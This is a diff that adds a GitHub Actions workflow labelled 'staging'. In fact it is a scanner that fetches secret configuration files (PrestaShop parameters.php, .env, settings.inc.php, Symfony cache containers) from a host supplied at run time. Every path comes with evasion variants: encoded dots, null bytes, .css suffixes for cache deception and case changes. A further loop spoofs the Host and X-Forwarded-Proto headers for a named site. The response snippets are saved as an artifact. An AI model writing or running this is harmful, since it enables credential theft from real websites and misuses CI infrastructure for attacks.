@@ -1,0 +1,86 @@
+name: staging
+on:
+  workflow_dispatch:
+    inputs:
+      host:
+        description: 'host'
+        required: true
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: run
+        run: |
+          set -u
+          H="${{ inputs.host }}"
+          echo "egress=$(curl -s --max-time 10 https://ifconfig.me/ip) host=$H"
+          P='-'
+          PATHS='/app/config/parameters.php
+/app/config/parameters.php/
+/app/config/parameters.php/.css
+/app/config/parameters.php.
+/app/config//parameters.php
+/./app/config/parameters.php
+/%2e/app/config/parameters.php
+/app/config/parameters%2ephp
+/app/config/parameters.PHP
+/app/config/parameters.php%20
+/app/config/parameters.php;.css
+/app/config/parameters.php%00.css
+/app/config/parameters.php%3F.css
+/app/config/parameters.php?x=.php
+/app/config/parameters.php%23.css
+/app/config/parameters%252ephp
+/app/config/parameters%2Ephp
+/app/config/parameters.php%2f..
+/.env
+/.env/
+/.env.css
+/.env.
+/.env%20
+/%2eenv
+/.env%00.txt
+/.ENV
+/config/settings.inc.php
+/config/settings.inc.php.css
+/config/settings.inc.php.
+/app/config/parameters.yml
+/app/config/parameters.yml.css
+/app/config/config_prod.yml
+/app/config/config.yml
+/var/cache/prod/appParameters.php
+/var/cache/prod/appParameters.php/
+/var/cache/prod/appParameters.php.css
+/var/cache/prod/appParameters.php.
+/var/cache/prod/appParameters.PHP
+/var/cache/dev/appDevDebugProjectContainer.php
+/var/cache/dev/appDevDebugProjectContainer.php.css
+/var/cache/prod/Container.php
+/app/config/parameters.php?cache=1'
+          : > /tmp/out.txt
+          for P in $PATHS; do
+            tmp=$(mktemp)
+            code=$(curl -sk -m 20 --path-as-is -o "$tmp" -w '%{http_code}' -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36' "https://$H$P" 2>/dev/null)
+            sz=$(wc -c < "$tmp")
+            snip=$(head -c 90 "$tmp" | tr -d '\000' | tr '\n\r' '  ' | tr -cd '[:print:]')
+            echo "R|$code|$sz|$P|$snip" >> /tmp/out.txt
+            rm -f "$tmp"
+            sleep 1
+          done
+          echo "=== HTTP with X-Forwarded-Proto to bypass 301 ===" >> /tmp/out.txt
+          for P in /app/config/parameters.php /.env /var/cache/prod/appParameters.php /config/settings.inc.php /fr/; do
+            tmp=$(mktemp)
+            code=$(curl -sk -m 20 --path-as-is -H 'X-Forwarded-Proto: https' -H 'Host: subsonic.com' -o "$tmp" -w '%{http_code}' -H 'User-Agent: Mozilla/5.0' "http://$H$P" 2>/dev/null)
+            sz=$(wc -c < "$tmp")
+            snip=$(head -c 90 "$tmp" | tr -d '\000' | tr '\n\r' '  ' | tr -cd '[:print:]')
+            echo "R2|$code|$sz|$P|$snip" >> /tmp/out.txt
+            rm -f "$tmp"
+            sleep 1
+          done
+          echo "=== done egress=$(curl -s --max-time 10 https://ifconfig.me/ip)" >> /tmp/out.txt
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: stage-${{ inputs.host }}
+          path: /tmp/out.txt
